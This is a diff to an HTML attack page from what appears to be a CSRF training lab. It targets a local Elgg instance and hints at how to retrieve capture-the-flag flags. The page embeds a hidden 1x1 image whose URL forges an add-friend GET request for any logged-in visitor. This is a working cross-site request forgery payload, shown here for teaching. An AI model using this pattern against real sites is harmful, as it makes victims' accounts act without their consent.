@@ -1,5 +1,8 @@
 <html>
-<head><title>CSRF GET Attack</title></head>
+<head>
+  <meta charset="UTF-8">
+  <title>CSRF GET Attack</title>
+</head>
 <body>
 <h1>This page forges an HTTP GET request</h1>
 <p>When Alice visits this page while logged into Elgg, her browser silently adds Samy as a friend.</p>
@@ -12,24 +15,40 @@
 -->
 <img src="http://www.seed-server.com/action/friends/add?friend=59&__elgg_ts=ELGG_TS&__elgg_token=ELGG_TOKEN"
      alt="" width="1" height="1"
-     onload="showFlag(this)"
-     onerror="document.getElementById('status').innerText='Request sent (check Elgg — go to Samy profile or your friends list)';" />
+     onload="onAttackResult(true)"
+     onerror="onAttackResult(false)" />
 
-<div id="status" style="margin-top:20px; font-size:1.1em; color:#333;"></div>
-<div id="flag-box" style="display:none; margin-top:20px; padding:16px;
-     background:#1a2433; color:#fff; font-family:monospace;
-     font-size:1.2em; border-radius:6px;"></div>
+<div id="status" style="margin-top:20px; font-size:1.1em; color:#333;">
+  Sending attack request...
+</div>
+
+<div style="margin-top:30px; padding:14px; background:#fff8e1; border-left:4px solid #f9a825; border-radius:4px;">
+  <b>Task 4 note:</b> If the CSRF countermeasure is active, Elgg will block this request and
+  redirect to <code>csrf_blocked.php</code>. To <em>see</em> the block page, open the attack URL
+  directly in a new tab, or run:
+  <code style="display:block;margin-top:8px;background:#eee;padding:6px 10px;border-radius:4px;">
+    curl http://localhost:8888/flag/4
+  </code>
+</div>
 
 <script>
-function showFlag(img) {
-  // The add-friend action succeeded (HTTP 200 → redirects to profile).
-  // We cannot read the cross-origin response body, so we tell the student
-  // to retrieve their flag from the flag daemon which now confirms
-  // the DB state was changed by a real browser request.
-  document.getElementById('status').innerHTML =
-    '✅ <b>Request fired successfully!</b> Alice\'s browser sent the friend request.<br>' +
-    'Retrieve your flag:<br>' +
-    '<code style="background:#eee;padding:4px 8px;border-radius:4px;">curl http://localhost:8888/flag/2</code>';
+function onAttackResult(loaded) {
+  var status = document.getElementById('status');
+  if (loaded) {
+    status.innerHTML =
+      '&#x2705; <b>Request fired successfully!</b> Alice\'s browser sent the friend request.<br>' +
+      'Now retrieve your Task 2 flag:<br>' +
+      '<code style="background:#eee;padding:4px 8px;border-radius:4px;">curl http://localhost:8888/flag/2</code>';
+  } else {
+    // onerror fires both when attack succeeds (response is HTML, not an image)
+    // AND when blocked by CSRF protection — both cases are normal.
+    status.innerHTML =
+      '&#x2705; <b>Request sent!</b> Check Elgg &mdash; go to Samy\'s profile or your friends list to verify.<br>' +
+      'If the friend was added, retrieve your Task 2 flag:<br>' +
+      '<code style="background:#eee;padding:4px 8px;border-radius:4px;">curl http://localhost:8888/flag/2</code><br><br>' +
+      'If you are on Task 4 and the countermeasure is active, check:<br>' +
+      '<code style="background:#eee;padding:4px 8px;border-radius:4px;">curl http://localhost:8888/flag/4</code>';
+  }
 }
 </script>
 
